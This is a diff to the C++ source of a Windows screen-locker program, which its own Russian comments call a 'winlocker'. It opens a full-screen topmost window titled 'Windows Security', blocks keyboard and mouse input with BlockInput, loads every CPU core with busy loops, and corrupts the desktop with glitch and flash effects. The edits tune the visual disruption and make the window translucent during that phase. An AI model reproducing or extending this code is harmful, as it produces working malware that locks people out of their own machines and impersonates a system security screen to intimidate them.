@@ -12,6 +12,7 @@
 #include <cstring>
 #include <cctype>
 #include <wincrypt.h>
+#include <dwmapi.h>
 
 #include "angel_data.h"
 
@@ -20,6 +21,7 @@
 #pragma comment(lib, "crypt32.lib")
 #pragma comment(lib, "advapi32.lib")
 #pragma comment(lib, "shell32.lib")
+#pragma comment(lib, "dwmapi.lib")
 
 using namespace Gdiplus;
 
@@ -32,6 +34,7 @@ std::vector<std::thread> stressThreads;
 
 int phase = 0;
 ULONGLONG phaseStart = 0;
+int glitchFrame = 0;
 
 GdiplusStartupInput gdiplusStartupInput;
 ULONG_PTR gdiplusToken;
@@ -51,18 +54,15 @@ std::string SanitizeBase64(const std::string& s) {
 void LoadImageFromBase64(const std::string& raw) {
     std::string b64 = SanitizeBase64(raw);
     if (b64.empty()) return;
-
     DWORD sz = 0;
     if (!CryptStringToBinaryA(b64.c_str(), 0, CRYPT_STRING_BASE64, NULL, &sz, NULL, NULL)) return;
     std::vector<BYTE> data(sz);
     if (!CryptStringToBinaryA(b64.c_str(), 0, CRYPT_STRING_BASE64, data.data(), &sz, NULL, NULL)) return;
-
     HGLOBAL hMem = GlobalAlloc(GMEM_MOVEABLE, data.size());
     if (!hMem) return;
     void* pMem = GlobalLock(hMem);
     memcpy(pMem, data.data(), data.size());
     GlobalUnlock(hMem);
-
     IStream* stream = NULL;
     if (SUCCEEDED(CreateStreamOnHGlobal(hMem, TRUE, &stream)) && stream) {
         angelImage = Image::FromStream(stream);
@@ -134,78 +134,84 @@ void RemoveFromStartup() {
 void BurnCPU() {
     volatile unsigned long long x = 1;
     while (glitchRunning) {
-        for (int i = 0; i < 200000; i++) x = x * 1664525 + 1013904223;
-        Sleep(0);
+        for (int i = 0; i < 100000; i++) x = x * 1664525 + 1013904223;
+        Sleep(1);
     }
 }
 
-void StartGlitchThread() {
-    // Нагрузка на CPU
+void StartGlitchThread(HWND hwnd) {
     int cores = std::thread::hardware_concurrency();
     if (cores < 1) cores = 4;
     for (int i = 0; i < cores; i++) stressThreads.emplace_back(BurnCPU);
 
-    // Поток глитча ровно 8 секунд
-    std::thread([]() {
+    std::thread([hwnd]() {
         HDC hdc = GetDC(NULL);
         int sw = GetSystemMetrics(SM_CXSCREEN);
         int sh = GetSystemMetrics(SM_CYSCREEN);
         ULONGLONG start = GetTickCount64();
-        int frame = 0;
 
         while (glitchRunning && GetTickCount64() - start < 8000) {
-            frame++;
-
-            // 1. Инверсия всего экрана каждые 4 кадра
-            if (frame % 4 == 0) {
-                BitBlt(hdc, 0, 0, sw, sh, hdc, 0, 0, NOTSRCCOPY);
-            }
-
-            // 2. Сдвиг горизонтальных полос ("течет экран")
-            for (int i = 0; i < 12; i++) {
+            glitchFrame++;
+            // 1. Горизонтальные полосы (сдвиг) — рабочий стол "течет"
+            for (int i = 0; i < 5; i++) {
                 int y = rand() % sh;
-                int h = 10 + rand() % 80;
-                int dx = (rand() % 400) - 200;
+                int h = 20 + rand() % 60;
+                int dx = (rand() % 100) - 50; // небольшой сдвиг, чтобы было видно стол
                 BitBlt(hdc, dx, y, sw, h, hdc, 0, y, SRCCOPY);
             }
 
-            // 3. Растяжение/сжатие случайных областей
+            // 2. Легкое искажение (инверсия только маленьких областей)
             for (int i = 0; i < 3; i++) {
                 int x = rand() % sw;
                 int y = rand() % sh;
-                int w = 100 + rand() % 400;
-                int h = 100 + rand() % 300;
-                StretchBlt(hdc, x, y, w * (rand() % 3 + 1), h * (rand() % 2 + 1), hdc, x, y, w, h, SRCCOPY);
+                int w = 50 + rand() % 150;
+                int h = 20 + rand() % 80;
+                BitBlt(hdc, x, y, w, h, hdc, x, y, NOTSRCCOPY);
             }
 
-            // 4. Случайные цветные вспышки/квадраты
-            for (int i = 0; i < 6; i++) {
-                HBRUSH br = CreateSolidBrush(RGB(rand() % 256, rand() % 256, rand() % 256));
+            // 3. Растяжение по горизонтали (эффект глитча)
+            for (int i = 0; i < 2; i++) {
+                int y = rand() % sh;
+                StretchBlt(hdc, 0, y, sw, 30, hdc, 0, y, sw / 2, 30, SRCCOPY);
+            }
+
+            // 4. Красные/белые вспышки (короткие)
+            if (glitchFrame % 6 == 0) {
+                HBRUSH br = CreateSolidBrush(RGB(200, 0, 0));
                 RECT r = { rand() % sw, rand() % sh, rand() % sw, rand() % sh };
                 FillRect(hdc, &r, br);
                 DeleteObject(br);
             }
 
-            // 5. Красные "кровавые" полосы
-            HBRUSH red = CreateSolidBrush(RGB(200, 0, 0));
-            for (int i = 0; i < 2; i++) {
-                int y = rand() % sh;
-                RECT r = { 0, y, sw, y + 5 + rand() % 15 };
-                FillRect(hdc, &r, red);
-            }
-            DeleteObject(red);
-
-            // 6. Дрожание (сдвиг всего экрана)
-            if (frame % 5 == 0) {
-                BitBlt(hdc, (rand() % 30) - 15, (rand() % 30) - 15, sw, sh, hdc, 0, 0, SRCCOPY);
+            // 5. Дрожание всего экрана (очень маленькое)
+            if (glitchFrame % 8 == 0) {
+                BitBlt(hdc, (rand() % 6) - 3, (rand() % 6) - 3, sw, sh, hdc, 0, 0, SRCCOPY);
             }
 
-            Sleep(30);
+            // 6. Само окно винлокера тоже дрожит/смещается
+            if (hwnd) {
+                RECT wr;
+                GetWindowRect(hwnd, &wr);
+                int wx = (rand() % 10) - 5;
+                int wy = (rand() % 10) - 5;
+                SetWindowPos(hwnd, HWND_TOPMOST, wx, wy, wr.right - wr.left, wr.bottom - wr.top, SWP_NOACTIVATE | SWP_NOSIZE);
+            }
+
+            Sleep(40);
         }
+
         ReleaseDC(NULL, hdc);
         glitchRunning = false;
         for (auto& t : stressThreads) if (t.joinable()) t.join();
         stressThreads.clear();
+
+        // После глитча убираем прозрачность
+        if (hwnd) {
+            LONG_PTR exStyle = GetWindowLongPtrW(hwnd, GWL_EXSTYLE);
+            exStyle &= ~WS_EX_LAYERED;
+            SetWindowLongPtrW(hwnd, GWL_EXSTYLE, exStyle);
+            SetWindowPos(hwnd, HWND_TOPMOST, 0, 0, sw, sh, SWP_NOACTIVATE | SWP_SHOWWINDOW);
+        }
     }).detach();
 }
 
@@ -264,10 +270,14 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         HDC hdc = BeginPaint(hwnd, &ps);
         RECT rect;
         GetClientRect(hwnd, &rect);
-        FillRect(hdc, &rect, (HBRUSH)GetStockObject(BLACK_BRUSH));
-        SetBkMode(hdc, TRANSPARENT);
 
-        if (phase == 1) {
+        if (phase == 0) {
+            // В фазе глитча окно почти прозрачно (виден рабочий стол)
+            SetBkMode(hdc, TRANSPARENT);
+            // Ничего не рисуем, фон прозрачный
+        } else if (phase == 1) {
+            FillRect(hdc, &rect, (HBRUSH)GetStockObject(BLACK_BRUSH));
+            SetBkMode(hdc, TRANSPARENT);
             if (angelImage) {
                 Graphics g(hdc);
                 int cx = rect.right / 2;
@@ -280,6 +290,8 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
                 g.DrawImage(angelImage, cx - iw/2, cy - ih/2, iw, ih);
             }
         } else if (phase == 2) {
+            FillRect(hdc, &rect, (HBRUSH)GetStockObject(BLACK_BRUSH));
+            SetBkMode(hdc, TRANSPARENT);
             SetTextColor(hdc, RGB(255, 255, 255));
 
             HFONT hFontTitle = CreateFontW(32, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
@@ -361,7 +373,6 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
 
 int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
     GdiplusStartup(&gdiplusToken, &gdiplusStartupInput, NULL);
-    StartGlitchThread();
 
     WNDCLASSW wc = {0};
     wc.lpfnWndProc = WndProc;
@@ -372,12 +383,20 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     RegisterClassW(&wc);
 
     hMainWnd = CreateWindowExW(
-        WS_EX_TOPMOST | WS_EX_TOOLWINDOW,
+        WS_EX_TOPMOST | WS_EX_TOOLWINDOW | WS_EX_LAYERED,
         L"LockWindow", L"Windows Security",
         WS_POPUP | WS_VISIBLE,
         0, 0, GetSystemMetrics(SM_CXSCREEN), GetSystemMetrics(SM_CYSCREEN),
         NULL, NULL, hInstance, NULL
     );
+
+    // Прозрачность окна на фазе глитча (чтобы видеть рабочий стол)
+    SetLayeredWindowAttributes(hMainWnd, 0, 40, LWA_ALPHA);
+
+    // Запускаем глитч и нагрузку
+    StartGlitchThread(hMainWnd);
+
+    // Через 8 секунд окно снова станет непрозрачным (обработка в потоке)
 
     BlockInput(TRUE);
 
